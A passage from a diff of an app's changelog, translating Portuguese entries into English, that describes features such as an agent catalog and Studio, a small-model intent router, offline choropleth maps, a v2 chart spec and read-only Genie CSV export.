-  CAN QUERY do Databricks vale; o app nunca usa a própria credencial). Sem permissão, o cartão some por 10 minutos só
-  para aquele usuário. Os Agent Services do Unity Catalog ainda não aparecem: o Databricks não oferece como chamá-los.
-  O administrador pode desligar a fonte com `agents.unity` na política de ferramentas.
-- **Roteador de intenção com o OpenJev (Qwen3.5 4B), atrás de `INTENT_ROUTER`.** O classificador de intenção
-  do turno (deck, documento, planilha, imagem, dados da empresa) agora pode consultar o OpenJev no System One:
-  uma única requisição em lote por turno, com uma pergunta de sim/não por rota e por ferramenta habilitada
-  (cerca de 0,3 s e US$ 0,04 por 1.000 turnos). Regras sobre as probabilidades e o sinal dos regex decidem
-  quando o modelo está confiante. `INTENT_ROUTER=race` (padrão: os dois saem juntos; o OpenJev decide quando confiante e o Haiku é abortado,
-  senão o Haiku decide; se os dois falham, decidem os regex), `shadow` (o Haiku decide; o OpenJev roda em
-  paralelo, sem ser aguardado, e só alimenta a telemetria) e `haiku` (só o classificador de antes: a reversão).
-  No re-score offline de 40 itens novos, o race acertou 40/40, igual ao Haiku, com 7/7 de recall de deck nos
-  pedidos multi-rota. O roteador nunca remove uma ferramenta habilitada nem a busca na web: o veredito sobre
-  elas é só dica e telemetria. `INTENT_OPENJEV_ENDPOINT` troca o modelo (padrão `system.ai.openjev-qwen35-4b`);
-  vazio, ou um workspace sem o endpoint (404), volta ao Haiku com uma linha de log. Cada chamada vira uma linha
-  `intent_openjev` no taxímetro (entrada US$ 0,042 por 1M de tokens, saída 0), o modelo não entra no seletor e o
-  evento `intent_router` leva só decisões e probabilidades, nunca o texto da mensagem. Operações §6.18 (EN,
+- Global switch `agents_catalog_enabled`: when off, `GET /api/agent-catalog` answers `404 agents_disabled` and the source registry does not list, resolve or run agents (including old `agent:<key>` references from a turn started before the switch), on the three turn paths and in unattended execution.
+- The `agents_catalog_enabled` switch fails closed: if reading the setting fails, the catalog and agent tools are turned off (same `agents_disabled` response), and the agent code's logs record only an error code and ids, never the exception text.
+- **Agents tab** (`#/agents`): a single list with only the agents the person can use, from any origin. The origin
+  badge (Studio, A2A, Unity Gateway) is the only difference between them. Filters All, Mine, Shared with
+  me, Unity Gateway and A2A, search by name or description, and a details panel with "Usar no chat", which opens
+  a new chat with the agent's `@` chip already in the message field. Unity Gateway and A2A show a clear empty
+  state while there are no agents from those origins; an origin that did not respond is called out, without hiding the others.
+  When the administrator turns agents off, the tab says so. Texts in Portuguese, English and Spanish.
+- "Criar agente" opens the Agent Studio entry (`#/agents/new`), which for now says the Studio is not yet
+  available in this version.
+- **Agent Studio** (`#/agents/studio/:id`): the visual agent editor. Node palette (trigger, model, agent with
+  tools, condition, join, approval, response and artifact), canvas with connections, and an inspector generated from
+  the server's node catalog. Validation errors appear on the node itself, in red and with text. You can
+  run the agent watching each step live (with working time and waiting time), answer the approval request,
+  save the draft, publish versions and load an old version as a draft. If someone else saved
+  first, the Studio offers "Recarregar e reaplicar", which brings in their version and puts your changes on top. The palette
+  and the inspector work with the keyboard alone (including connecting nodes) and there is a guided tour, which can be skipped and
+  redone with the "Tour" button. Text in Portuguese, English and Spanish; the Studio is loaded in its own chunk.
+- "Criar agente" now asks for the name and opens the Studio for the new agent; the details panel of a Studio agent
+  gains "Editar no Studio" for owners and editors.
+- **Agent sharing in the Studio.** The agent's creator shares it with people and groups as editor or user, requests sharing with the whole workspace or the whole account (an administrator approves or rejects with a reason) and can withdraw the request or stop sharing what was already approved. A user member reads the published version and duplicates it.
+- **Queue of broad shares in Settings → Admin → Agents**, with the connectors and the read-only definition of the version; approving sends the hash of the reviewed version. The bell in the sidebar notifies the agent's creator of the decision, with the reason and the agent's name.
+- `PUT /api/studio-agents/:id/members` points out each refused row (`errors: [{ index, kind, principal, code }]`), and the dialog marks the row; what the person changes while the save is in progress is no longer overwritten by the response.
+- **Databricks agents (Model Serving) enter the agent catalog.** The agent endpoints that the user themself can see appear
+  as cards and can be called in the chat with `@`, always with their identity (Databricks CAN QUERY permission applies;
+  the app never uses its own credential). Without permission, the card disappears for 10 minutes for that user only. Unity
+  Catalog Agent Services do not appear yet: Databricks offers no way to call them. The admin can turn the source off with
+  `agents.unity` in the tool policy.
+- **Intent router with OpenJev (Qwen3.5 4B), behind `INTENT_ROUTER`.** The turn's intent classifier
+  (deck, document, spreadsheet, image, company data) can now query OpenJev on System One:
+  a single batched request per turn, with one yes/no question per route and per enabled tool
+  (about 0.3 s and US$ 0.04 per 1,000 turns). Rules over the probabilities and the regex signal decide
+  when the model is confident. `INTENT_ROUTER=race` (default: both go out together; OpenJev decides when confident and Haiku is aborted,
+  otherwise Haiku decides; if both fail, the regexes decide), `shadow` (Haiku decides; OpenJev runs in
+  parallel, is not awaited, and only feeds telemetry) and `haiku` (only the previous classifier: the rollback).
+  In the offline re-score of 40 new items, race got 40/40 right, the same as Haiku, with 7/7 deck recall on
+  multi-route requests. The router never removes an enabled tool or web search: its verdict on
+  them is only a hint and telemetry. `INTENT_OPENJEV_ENDPOINT` swaps the model (default `system.ai.openjev-qwen35-4b`);
+  empty, or a workspace without the endpoint (404), falls back to Haiku with a log line. Each call becomes an
+  `intent_openjev` line in the usage ledger (input US$ 0.042 per 1M tokens, output 0), the model does not appear in the picker, and the
+  `intent_router` event carries only decisions and probabilities, never the message text. Operations §6.18 (EN,
   pt-BR, es).
-- **Geometria dos mapas, offline e no próprio app.** Países (Natural Earth 1:110m, domínio público), os 27 estados e os
-  5.570 municípios (IBGE, CC BY 4.0) são simplificados e projetados na hora de gerar (`node scripts/geo/build-geo.mjs`) e
-  ficam versionados em `shared/geo/data` (arquivos com hash no nome, `manifest.json` e `NOTICE` com licença e atribuição
-  «Fonte: IBGE»). O mundo usa Equal Earth e o Brasil usa uma cônica de áreas iguais, então a área colorida de um mapa
-  coroplético continua honesta. Reexecutar o script com as mesmas fontes gera os mesmos bytes.
-- **`GET /api/geo/:file`** serve esses arquivos no mesmo domínio (sem tiles nem CDN): só nomes listados no manifesto
-  respondem, tudo o mais é 404; os arquivos com hash saem com `Cache-Control: public, immutable`.
-- **Mapas no servidor: casamento de regiões, layout e SVG.** `matchGeo` (`shared/geo/match.ts`) lê uma coluna de rótulos como
-  países (ISO 2/3 e nomes em pt, en e es), estados (sigla, `BR-SP`, nome, código IBGE) ou municípios (código de 7 dígitos,
-  «Nome - UF», «Nome/UF», «Nome (UF)»; um nome solto que existe em vários municípios nunca é adivinhado) e exige 80% de acerto.
-  `layoutMap` e `mapToSvg` (`shared/geo/layout.ts`) pintam o coroplético (5 classes por quantis, divergente quando cruza zero,
-  «sem dados») e o mapa de pontos (raio em raiz quadrada, cor por grupo só até 3 grupos) com cores já resolvidas: o SVG não
-  tem `var(`, nem referência externa.
-- **Candidatos de gráfico trazem um descritor `geo`.** Uma tabela por UF, estado ou país (ou com colunas lat/lng) ganha
-  `geo` no candidato (camada, arquivo, casadas/total e as linhas já com a chave); o tipo do gráfico continua sendo escolha do
-  modelo, e o texto dos candidatos só avisa que um mapa é possível. Uma tabela de 27 UFs, uma linha por UF, agora vira candidato.
-- **Planilha com coroplético.** Um gráfico `choropleth` numa aba vira uma escala de cor nativa sobre a coluna de valores, uma
-  coluna «Chave geográfica» ao lado da tabela e a nota de atribuição (Natural Earth · IBGE). Se a coluna não é geografia, fica
-  só a tabela.
-- **Mapas coroplético e por coordenadas no chat.** Quando o modelo escolhe `choropleth` ou `pointmap`, o bloco de
-  gráfico desenha o mapa em SVG a partir da geometria de `/api/geo` (buscada sob demanda, com esqueleto até chegar,
-  sem nenhuma requisição externa): UFs e países por região, ou pontos por latitude e longitude sobre o Brasil ou o
-  mundo. Dois rótulos que apontam para a mesma região mantêm o primeiro e nunca são somados; o que não encontra região
-  aparece na contagem "sem correspondência". Tem dica ao passar o mouse, legenda, atribuição "Natural Earth · IBGE",
-  paletas separadas para claro e escuro, exportação em PNG e a visão em tabela como caminho de teclado e leitor de
-  tela (o texto alternativo cita a maior e a menor região). A política de gráficos e o guia do modelo passaram a
-  citar os dois tipos; o servidor nunca troca o tipo escolhido. O preview de planilha também desenha o mapa de um
-  gráfico `choropleth`. Ideia de jcsn13 (#181).
-- **Mapas coropléticos e de pontos nos slides.** Uma figura `data-prism-chart` do tipo `choropleth` ou `pointmap` agora é
-  desenhada no preview, no editor e na exportação com o mesmo layout do mapa do chat e as cores do design system do deck.
-  A geometria (embutida, sem tiles nem CDN) carrega depois da primeira pintura: até lá a figura fica como o espaço reservado
-  salvo, e um mapa cujos rótulos não casam com as regiões vira tabela. O slide salvo guarda só o atributo, nunca geometria.
-- **No .pptx o mapa é uma imagem PNG**, como os demais gráficos (sem formas nativas). A exportação espera a geometria
-  carregar antes de rasterizar, então nunca sai uma figura vazia. O modelo de geração de slides agora conhece os dois tipos de mapa.
-- **Miniaturas de pré-visualização dos artefatos**: os cards da aba Artefatos, os cards de planilha e
-  documento no chat e cada linha do painel de versões mostram a miniatura 16:9 do artefato
-  (`ArtifactThumbnail`, `<img>` preguiçoso vindo de `thumbnailUrl`). Sem URL (`ARTIFACT_THUMBNAILS=off`),
-  em erro ou em 204, o card mantém o ícone do tipo, sem deslocar o layout. Nenhuma tela de admin as exibe.
-- **Especificação de gráfico v2 (`shared/chartSpec.ts`), sem mudança visível ainda.** O modelo passa a escolher o tipo do gráfico e
-  o formato (eixos, rótulos, destaque, anotações, legenda, ordem); este PR entrega só a base pura que valida e deriva essa escolha:
-  21 tipos (`bar`, `line`, `area`, `combo`, `scatter`, `bubble`, `histogram`, `box`, `heatmap`, `treemap`, `waterfall`, `funnel`,
-  `sankey`, `pie`, `donut`, `kpi`, `bullet`, `slope`, `dumbbell`, `choropleth`, `pointmap`) e o objeto `format`.
-- **`validateChartSpec` só remove o que não dá para desenhar e nunca troca a escolha do modelo.** Um erro fatal (tipo desconhecido,
-  forma errada, pizza com valor negativo, ciclo no sankey, spec acima de 48 KB) vira tabela com nota; o resto é reparado e vira um
-  código de problema. Os problemas trazem só o código e um caminho estrutural, nunca rótulo nem valor.
-- **`chartDerive`** calcula o que o modelo não deve calcular (faixas de histograma, quartis de Tukey do boxplot, degraus da
-  cascata, média e mediana de linhas de referência, pilha em 100%, ordenação) e **`chartSpecUpgrade`** converte os blocos v1
-  (`chartType` + `series`) de e para o v2, com identidade para os 8 tipos antigos. `chartProfile.classifyLabels` (do #253) descreve
-  os rótulos (temporal, ordinal ou categórico) como fato para o modelo, e `chartDataSignature` passa a incluir o tipo.
-- **O validador não coage nem engole.** Um número escrito como texto (`"4"`) é do tipo errado: vira problema `unknown_key` e o ponto
-  sai (nunca é convertido). Chaves desconhecidas dentro de séries, pontos, nós, ligações e itens também viram problema. Os tetos de
-  256 KB (entrada) e 48 KB (spec final) contam bytes UTF-8, não unidades UTF-16.
-- **Os gráficos do chat passam a ser desenhados com ECharts** a partir do spec v2 que o modelo escolheu: os 19 tipos que não são mapas (barras, linhas, área, combo, dispersão, bolhas, histograma, boxplot, mapa de calor, treemap, cascata, funil, sankey, pizza, rosca, indicador, bullet, inclinação e haltere), com eixos, rótulos de dados, destaque, anotações, legenda, ordenação e orientação como o modelo definiu. O renderizador nunca troca o tipo. Dica de ferramenta, alternar série pela legenda, destaque ao passar o mouse, zoom, Gráfico/Tabela, PNG, CSV e "Redefinir zoom" funcionam em todos. Textos do modelo são sempre texto: tooltips e rótulos usam formatadores nossos que escapam HTML (`shared/chart/*`).
-- **Exportar os dados do gráfico em CSV** (`Exportar dados (CSV)`), com células de texto que parecem fórmula neutralizadas.
-- **`CHART_ENGINE`**: `legacy` mantém o caminho Recharts para os 8 tipos v1 (chave `prism.chartEngine` no `localStorage` ou `VITE_CHART_ENGINE` no build); qualquer outro tipo vira tabela.
-- **`scripts/check-chart-chunks.mjs`** (`npm run check:chart-chunks`): lê o manifest do build e falha se algum chunk de gráfico passar de 250 KB gzip ou se o bundle inicial crescer.
-- **O modelo escolhe o gráfico e o servidor o entrega como está (CH3).** O bloco `chart` agora é a especificação v2
-  (`{"type":"chart","v":2,"spec":{type,data,format}}`), validada nos dois modos (referência a um candidato ou dados em
-  linha) e também nos blocos v1, que continuam aceitos. O tipo e o `format` que o modelo escolheu (eixos, rótulos de
-  dados, destaque, anotações, legenda, ordem) chegam ao renderizador sem troca nem reordenação; só o que não pode ser
-  desenhado é removido, e um gráfico que não pode ser desenhado vira uma tabela com o rodapé discreto. Cada gráfico
-  guardado carrega `chartId` (`c:<mensagem>:<n>`), base da edição de formato por tool (CH4).
-- **Guia de gráficos sob demanda.** O núcleo da política de gráficos ficou curto (cerca de 770 tokens) e a referência
-  completa (quando cada tipo serve, todos os controles de formato, o método de storytelling e seis exemplos) só entra
-  em turnos de gráfico ou de dados (`detectCapabilities` ganhou `chart`). `CHART_SPEC=v1` restaura o texto antigo e
-  grava blocos v1.
-- **Observabilidade dos gráficos:** uma linha `chart_spec` por gráfico (tipo, modo, fatal, códigos de problema e
-  recursos de formato usados) e os contadores `chart_duplicate_dropped` e `chart_same_data_forms`, sem nenhum rótulo
-  ou valor.
-- **O modelo reformata um gráfico que já fez, sem reenviar os dados (`update_chart`).** Em outro turno, pedir "destaque o Sul",
-  "tire os rótulos" ou "troque para linhas" muda só o tipo e o formato: eixos, rótulos, legenda, destaque, anotações, números,
-  cores e título. O formato vai como um patch de mesclagem (um valor novo substitui, `null` remove, uma lista substitui inteira),
-  e os dados continuam exatamente os mesmos. Uma chave `data` é recusada com `unknown_key`, um tipo que não cabe nos dados volta
-  com a lista `compatible_types`, e o resultado é um gráfico novo logo abaixo do original (`derivedFrom`), que continua na
-  conversa. A ferramenta só aparece quando o chat já tem um gráfico, e vale nas três rotas de turno (chat, continuar e regenerar).
-- **Isolamento do `update_chart`:** a mensagem de outra pessoa, outra conversa da mesma pessoa, uma mensagem apagada, um gráfico
-  que virou tabela e um id malformado dão a mesma resposta "não encontrado".
-- **Gráficos nos slides: o modelo escolhe o tipo e o formato, e o slide guarda só o dado.** No deck HTML o modelo escreve uma figura
-  `data-prism-chart` com o mesmo spec v2 do chat (qualquer tipo, mais título com a conclusão, eixos, rótulos, destaque, anotações e
-  legenda) em vez de desenhar SVG à mão. O servidor valida o spec pelo mesmo caminho do chat e grava só o atributo canônico; um spec
-  que não pode ser desenhado vira uma tabela com os dados. Na pré-visualização, no editor e no documento da exportação o gráfico é
-  desenhado com as cores, a tinta e a fonte do design system selecionado (nada é ajustado a um DS específico: a leitura é por papel do
-  token, e uma cor de alta/baixa que some no fundo do DS é aproximada da tinta). O editor tira o desenho ao salvar. Decks antigos com
-  SVG desenhado à mão não mudam.
-- **`update_chart` também edita o gráfico de um slide** (`d:<deck>:<slide>:<n>`): só o atributo daquela figura é reescrito, os dados
-  ficam idênticos e o deck vira a versão seguinte pelo mesmo caminho do `update_deck`. Com o deck sendo gerado ou revisado a resposta
-  é 409 com a fase, antes de ler qualquer coisa; deck de outro chat, de outra pessoa, apagado ou id malformado dão o mesmo
+- **Map geometry, offline and inside the app itself.** Countries (Natural Earth 1:110m, public domain), the 27 states and the
+  5,570 municipalities (IBGE, CC BY 4.0) are simplified and projected at generation time (`node scripts/geo/build-geo.mjs`) and
+  are versioned in `shared/geo/data` (files with a hash in the name, `manifest.json` and `NOTICE` with license and attribution
+  «Fonte: IBGE»). The world uses Equal Earth and Brazil uses an equal-area conic, so the colored area of a
+  choropleth map stays honest. Rerunning the script with the same sources produces the same bytes.
+- **`GET /api/geo/:file`** serves those files on the same domain (no tiles or CDN): only names listed in the manifest
+  respond, everything else is 404; hashed files go out with `Cache-Control: public, immutable`.
+- **Server-side maps: region matching, layout and SVG.** `matchGeo` (`shared/geo/match.ts`) reads a label column as
+  countries (ISO 2/3 and names in pt, en and es), states (abbreviation, `BR-SP`, name, IBGE code) or municipalities (7-digit code,
+  «Nome - UF», «Nome/UF», «Nome (UF)»; a bare name that exists in several municipalities is never guessed) and requires an 80% match.
+  `layoutMap` and `mapToSvg` (`shared/geo/layout.ts`) paint the choropleth (5 quantile classes, diverging when it crosses zero,
+  «sem dados») and the point map (square-root radius, color by group only up to 3 groups) with already-resolved colors: the SVG has
+  no `var(` and no external reference.
+- **Chart candidates carry a `geo` descriptor.** A table by state (UF), state or country (or with lat/lng columns) gets
+  `geo` in the candidate (layer, file, matched/total and the rows already with the key); the chart type is still the model's
+  choice, and the candidates' text only says a map is possible. A table of 27 UFs, one row per UF, now becomes a candidate.
+- **Spreadsheet with choropleth.** A `choropleth` chart on a sheet becomes a native color scale over the values column, a
+  «Chave geográfica» column next to the table and the attribution note (Natural Earth · IBGE). If the column is not geography, only
+  the table remains.
+- **Choropleth and coordinate maps in chat.** When the model chooses `choropleth` or `pointmap`, the chart
+  block draws the map in SVG from the geometry of `/api/geo` (fetched on demand, with a skeleton until it arrives,
+  with no external request): states (UFs) and countries by region, or points by latitude and longitude over Brazil or the
+  world. Two labels that point to the same region keep the first and are never summed; whatever finds no region
+  shows up in the "sem correspondência" count. It has a hover tooltip, legend, "Natural Earth · IBGE" attribution,
+  separate light and dark palettes, PNG export and the table view as the keyboard and screen reader
+  path (the alt text names the largest and smallest region). The chart policy and the model guide now
+  mention both types; the server never swaps the chosen type. The spreadsheet preview also draws the map of a
+  `choropleth` chart. Idea from jcsn13 (#181).
+- **Choropleth and point maps in slides.** A `data-prism-chart` figure of type `choropleth` or `pointmap` is now drawn
+  in the preview, the editor and the export with the same layout as the chat map and the deck's design system colors.
+  The geometry (embedded, no tiles or CDN) loads after the first paint: until then the figure stays as the saved
+  placeholder, and a map whose labels do not match the regions becomes a table. The saved slide stores only the
+  attribute, never geometry.
+- **In the .pptx the map is a PNG image**, like the other charts (no native shapes). The export waits for the geometry
+  to load before rasterizing, so an empty figure is never produced. The slide generation model now knows both map
+  types.
+- **Artifact preview thumbnails**: the cards in the Artifacts tab, the spreadsheet and document cards
+  in chat and each row of the versions panel show the artifact's 16:9 thumbnail
+  (`ArtifactThumbnail`, a lazy `<img>` from `thumbnailUrl`). Without a URL (`ARTIFACT_THUMBNAILS=off`),
+  on error or on 204, the card keeps the type icon, without shifting the layout. No admin screen shows them.
+- **Chart spec v2 (`shared/chartSpec.ts`), no visible change yet.** The model now chooses the chart type and
+  the format (axes, labels, highlight, annotations, legend, order); this PR delivers only the pure foundation that validates and derives that choice:
+  21 types (`bar`, `line`, `area`, `combo`, `scatter`, `bubble`, `histogram`, `box`, `heatmap`, `treemap`, `waterfall`, `funnel`,
+  `sankey`, `pie`, `donut`, `kpi`, `bullet`, `slope`, `dumbbell`, `choropleth`, `pointmap`) and the `format` object.
+- **`validateChartSpec` only removes what cannot be drawn and never swaps the model's choice.** A fatal error (unknown type,
+  wrong shape, pie with a negative value, cycle in the sankey, spec above 48 KB) becomes a table with a note; the rest is repaired and becomes
+  an issue code. Issues carry only the code and a structural path, never a label or value.
+- **`chartDerive`** computes what the model should not compute (histogram bins, Tukey quartiles of the boxplot, waterfall
+  steps, mean and median of reference lines, 100% stacking, sorting) and **`chartSpecUpgrade`** converts v1 blocks
+  (`chartType` + `series`) to and from v2, with identity for the 8 old types. `chartProfile.classifyLabels` (from #253) describes
+  the labels (temporal, ordinal or categorical) as a fact for the model, and `chartDataSignature` now includes the type.
+- **The validator neither coerces nor swallows.** A number written as text (`"4"`) is the wrong type: it becomes an `unknown_key` issue and the point
+  is dropped (never converted). Unknown keys inside series, points, nodes, links and items also become an issue. The caps of
+  256 KB (input) and 48 KB (final spec) count UTF-8 bytes, not UTF-16 units.
+- **Chat charts are now drawn with ECharts** from the v2 spec the model chose: the 19 non-map types (bars, lines, area, combo, scatter, bubbles, histogram, boxplot, heat map, treemap, waterfall, funnel, sankey, pie, donut, gauge, bullet, slope and dumbbell), with axes, data labels, highlight, annotations, legend, sorting and orientation as the model defined them. The renderer never swaps the type. Tooltip, toggling a series via the legend, hover highlight, zoom, Chart/Table, PNG, CSV and "Redefinir zoom" work on all of them. Model text is always text: tooltips and labels use our own formatters that escape HTML (`shared/chart/*`).
+- **Export the chart data as CSV** (`Exportar dados (CSV)`), with text cells that look like formulas neutralized.
+- **`CHART_ENGINE`**: `legacy` keeps the Recharts path for the 8 v1 types (`prism.chartEngine` key in `localStorage` or `VITE_CHART_ENGINE` at build time); any other type becomes a table.
+- **`scripts/check-chart-chunks.mjs`** (`npm run check:chart-chunks`): reads the build manifest and fails if any chart chunk exceeds 250 KB gzip or if the initial bundle grows.
+- **The model chooses the chart and the server delivers it as is (CH3).** The `chart` block is now the v2 spec
+  (`{"type":"chart","v":2,"spec":{type,data,format}}`), validated in both modes (reference to a candidate or inline
+  data) and also in v1 blocks, which are still accepted. The type and `format` the model chose (axes, data labels,
+  highlight, annotations, legend, order) reach the renderer with no swap or reordering; only what cannot be drawn is
+  removed, and a chart that cannot be drawn becomes a table with a discreet footer. Each stored chart carries
+  `chartId` (`c:<mensagem>:<n>`), the basis for format editing by tool (CH4).
+- **On-demand chart guide.** The core of the chart policy became short (about 770 tokens) and the full reference (when
+  each type fits, every format control, the storytelling method and six examples) only enters chart or data turns
+  (`detectCapabilities` gained `chart`). `CHART_SPEC=v1` restores the old text and writes v1 blocks.
+- **Chart observability:** one `chart_spec` line per chart (type, mode, fatal, issue codes and format features used)
+  and the `chart_duplicate_dropped` and `chart_same_data_forms` counters, with no label or value.
+- **The model reformats a chart it already made, without resending the data (`update_chart`).** On another turn, asking "destaque o Sul",
+  "tire os rótulos" or "troque para linhas" changes only the type and the format: axes, labels, legend, highlight, annotations, numbers,
+  colors and title. The format goes as a merge patch (a new value replaces, `null` removes, a list replaces entirely),
+  and the data stays exactly the same. A `data` key is refused with `unknown_key`, a type that does not fit the data comes back
+  with the `compatible_types` list, and the result is a new chart right below the original (`derivedFrom`), which stays in the
+  conversation. The tool only appears when the chat already has a chart, and applies on the three turn routes (chat, continue and regenerate).
+- **`update_chart` isolation:** another person's message, another conversation of the same person, a deleted message, a chart
+  that became a table and a malformed id all get the same "não encontrado" response.
+- **Charts in slides: the model chooses the type and the form, and the slide stores only the data.** In the HTML deck the model writes a
+  `data-prism-chart` figure with the same v2 spec as the chat (any type, plus a conclusion title, axes, labels, highlight, annotations and
+  legend) instead of drawing SVG by hand. The server validates the spec through the same path as the chat and stores only the canonical attribute; a spec
+  that cannot be drawn becomes a table with the data. In the preview, in the editor and in the export document the chart is
+  drawn with the colors, ink and font of the selected design system (nothing is tuned to a specific DS: it is read by token
+  role, and an up/down color that disappears against the DS background is approximated to the ink). The editor strips the drawing on save. Old decks with
+  hand-drawn SVG do not change.
+- **`update_chart` also edits a slide's chart** (`d:<deck>:<slide>:<n>`): only that figure's attribute is rewritten, the data
+  stays identical and the deck becomes the next version through the same path as `update_deck`. While the deck is being generated or reviewed the response
+  is 409 with the phase, before reading anything; a deck from another chat, from another person, deleted, or a malformed id gives the same
   "não encontrado".
-- **Gráficos de planilha viram gráficos nativos do Excel com o formato que o modelo escolheu.** O tipo (barra, linha, área, combo,
-  dispersão, bolhas, histograma, cascata, pizza, rosca, slope) e o formato (título, eixos com escala log e formato de número, segundo
-  eixo, rótulos por ponto, destaque de um ponto ou série, empilhamento 100%, ordenação, legenda, linhas de meta) agora saem no
-  `.xlsx` como partes de gráfico editáveis (`c:dPt`, `c:dLbl`, `c:logBase`, `c:numFmt`), com as cores, a tinta e a fonte do design
-  system selecionado. Uma ordenação sobre uma tabela fora de ordem plota de um intervalo oculto `_prism_charts` (cópias vivas das
-  células, a tabela não muda); linhas de meta e cascatas usam o mesmo intervalo. Anotações que o Excel não desenha (notas, faixas)
-  viram uma legenda de uma linha abaixo do gráfico. Tipos que o Excel não desenha (box, treemap, funil, sankey, bullet, dumbbell, KPI,
-  mapa de pontos) continuam como a tabela, com uma nota; o servidor nunca troca o tipo. Planilhas e gráficos v1 saem byte a byte como antes.
-- **`update_chart` também edita o gráfico de uma planilha** (`s:<planilha>:<aba>:<n>`): só o tipo e o formato daquele gráfico mudam,
-  a tabela (os dados) fica idêntica e a planilha vira a versão seguinte pelo mesmo caminho do `update_spreadsheet`, com o mesmo
-  isolamento (409 com a planilha em edição; de outro chat, de outra pessoa, apagada ou id malformado dão o mesmo "não encontrado").
-- **Gráficos que o Excel não desenha ganham uma imagem na planilha.** Box, treemap, funil, sankey, bullet e dumbbell (e uma cascata que
-  cruza o zero) saem no `.xlsx` com a tabela e um PNG do gráfico ao lado, desenhado no servidor a partir do mesmo SVG do deck
-  (`@resvg/resvg-wasm`, sem addon nativo, sem navegador). O texto usa a fonte IBM Plex Sans embutida (licença OFL, `shared/chart/fonts/NOTICE`)
-  e as cores são as do design system selecionado. O título fica na célula acima da imagem e uma nota abaixo diz que é uma imagem estática.
-  Se a imagem passar do limite de tamanho (1,5 MB) ou o rasterizador não estiver disponível, a planilha mantém a tabela com a nota de antes.
-  O build copia o `.wasm` para `server-dist/resvg_bg.wasm`; o bundle de rollback (`legacy.cjs`) não leva o rasterizador e continua com a tabela e a nota.
-- **A tabela de uma planilha alimenta cada tipo do jeito que ele pede.** Funil lê a primeira coluna de valor; treemap, os valores positivos; bullet, valor e meta
-  (a segunda coluna); box agrupa as linhas por categoria que se repete (ou uma caixa por coluna); sankey lê origem, destino (coluna de texto) e valor, ou uma
-  matriz de fluxos (linhas são origens, colunas são destinos).
-- **Servidor do "Baixar resultado completo (CSV)" de respostas da Genie One.** A Genie devolve ao app só 50 linhas de amostra
-  (5.000 no máximo, no bloco interno dela), então o CSV de uma tabela do chat nunca trazia o resultado inteiro. Agora o
-  servidor guarda, junto da chamada de ferramenta, o SQL que a Genie executou (`chat_tool_calls.result_refs`, migração 0035; o
-  SQL nunca vai ao navegador) e, sob demanda, executa esse SQL de novo com o token **de quem baixa** (Statement Execution,
-  `EXTERNAL_LINKS` + CSV), de modo que filtros de linha e máscaras do Unity Catalog valem como na Genie. O arquivo é
-  transmitido por streaming, sem ficar na memória: BOM único, cabeçalho único, proteção contra fórmulas (`=`, `+`, `-`, `@`)
-  só em colunas de texto, teto de 1 GiB (`GENIE_EXPORT_MAX_BYTES` só pode baixar o teto), cancelamento do statement quando o
-  navegador desconecta ou passam 10 minutos. Pode exportar o dono do chat e, em chat de projeto, qualquer membro do projeto,
-  cada um com a própria identidade; quem recebeu um compartilhamento ao vivo não exporta. Rotas: `POST
-  /api/sessions/:id/messages/:messageId/tool-calls/:callId/full-export`, `GET|DELETE /api/full-exports/:exportId` e `GET
-  /api/full-exports/:exportId/file`. O recurso sai **desligado**: só `GENIE_FULL_EXPORT=on` o liga (qualquer outro valor, ou ausente, deixa as quatro rotas em 404 e tira `exportRefs` do payload das mensagens, então a interface não mostra nada). O botão na interface vem na tarefa seguinte.
-- **Somente leitura garantido pelo Databricks, não pelo nosso parser.** O SQL guardado vem de um modelo e um `SELECT` pode ter efeito
-  colateral (`SELECT create_file(...)` grava arquivos), e um analisador de texto não consegue provar o contrário. Por isso a execução
-  da exportação troca o token de quem baixa por um limitado a `sql:restricted-query` (`/oidc/v1/token`) e envia o statement só com ele:
-  o workspace recusa DML, DDL e acesso a volumes nessa sessão. Se a troca falhar, a rota responde `503 readonly_unavailable` e **nenhum**
-  statement é enviado (não há retorno ao token completo); a interface deve oferecer "Abrir na Genie". O token restrito faz uma única
-  requisição e não é guardado; status, blocos e cancelamento usam o token de quem baixa, porque o workspace os recusa ao token restrito.
-- **Só se exporta o que a Genie executou com sucesso.** Um item entra em `result_refs` apenas se `genie_get_query_result` disser
-  `ready` e `SUCCEEDED`, e o SQL é guardado byte a byte (se tiver NUL ou surrogate solto, que o `jsonb` não guarda, o item não é exportável).
-  A verificação de texto virou só de forma (`isSingleSelectStatement`): uma única consulta `SELECT`/`WITH ... SELECT`. A lista de palavras
-  proibidas saiu, e colunas chamadas `set`, `use`, `call` ou `copy` voltam a funcionar.
-- **Aviso de referências externas ao importar um kit de design system.** Ao importar um `.zip` ou pasta, o
-  Relatório da importação passa a listar, por host e tipo, o conteúdo externo que o kit mantém (`<link>` ou
-  `@import` do Google Fonts, fontes e imagens de CDN em `url()`, `<img src="https://…">`), explica que ele é
-  bloqueado para evitar vazamento de dados e orienta a colocar os arquivos dentro do `.zip`. O aviso não
-  bloqueia a importação e nada do que é guardado muda. O guia do usuário (en, pt-BR, es) ganhou a seção
-  correspondente. Os scripts locais dos cartões (arquivo ou inline) também entram: toda URL http(s) em literal de texto vira uma referência "outro", uma vez por host e arquivo (pode haver falso positivo; preferimos isso a perder um carregador). O inspetor de templates já importados não mostra a lista: o HTML guardado já perdeu os
-  `<link>` e `<script>` externos, então recalculá-la ficaria incompleta.
-- **Página de Observabilidade para admins (`#/observability`).** A aba Atividade mostra, para 7, 30 ou 90 dias, os totais, os
-  turnos por dia, os usuários (com detalhamento por usuário, que fica registrado na auditoria) e os recortes por tipo, modelo,
-  ferramenta e tipo de artefato. A aba Auditoria lista a trilha de auditoria dos admins, com filtros de ação e de autor e
-  paginação. Só metadados: a página nunca mostra o conteúdo de chats ou artefatos. Não há entrada na barra lateral para quem
-  não é admin, e o link direto mostra "apenas administradores".
-- **A fila de aprovação de agentes mora na Central de observabilidade.** A aba "Aprovações de agentes" aprova, rejeita
-  e revoga compartilhamentos amplos de agentes (rejeitar e revogar exigem um motivo de 1 a 500 caracteres), e a
-  entrada da barra lateral e a própria aba mostram quantos pedidos esperam decisão. Com as configurações de agentes
-  desligadas, a aba e o contador somem.
-- **O sino avisa quando um administrador revoga um compartilhamento seu**, com o motivo exibido como texto (pt, en e es).
-- **Núcleo do roteador de modelo (T3).** Novo cliente System One (`server/systemOne.ts`, nunca lança; um 404
-  suspende o endpoint por 10 minutos) e o núcleo do roteador (`server/modelRouter.ts`): duas perguntas
-  `choice` (nível de complexidade e nível de raciocínio, conjunto `r1`), limite rígido de 1 s,
